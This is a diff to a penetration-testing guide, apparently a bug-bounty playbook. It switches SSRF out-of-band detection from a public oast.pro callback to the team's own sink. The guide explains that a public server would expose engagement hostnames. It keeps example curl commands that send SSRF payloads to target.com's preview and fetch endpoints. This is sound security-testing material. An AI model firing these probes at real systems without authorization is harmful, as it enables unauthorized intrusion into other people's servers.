@@ -163,16 +163,16 @@ X-Cache headers revealing internal hostnames
 
 ### Basic Out-of-Band Detection
 ```bash
-# Using interactsh-client
-interactsh-client -v
+# Our OWN sink. NEVER a public oast.* server: it logs the engagement's hostnames for a stranger.
+cbh oob marker --engagement <engagement>      # payloads + the exact listener command
 
 # Test parameter
-CBH_PROJECT=<engagement> bbcurl -s "https://target.com/api/preview?url=https://YOUR_ID.oast.pro"
+CBH_PROJECT=<engagement> bbcurl -s "https://target.com/api/preview?url=https://<marker>.<session>.<our sink>"
 
 # With common headers that might unlock SSRF
 CBH_PROJECT=<engagement> bbcurl -s "https://target.com/api/fetch" \
   -H "Content-Type: application/json" \
-  -d '{"url":"https://YOUR_ID.oast.pro"}'
+  -d '{"url":"https://<marker>.<session>.<our sink>"}'
 ```
 
 ### Cloud Metadata Payloads
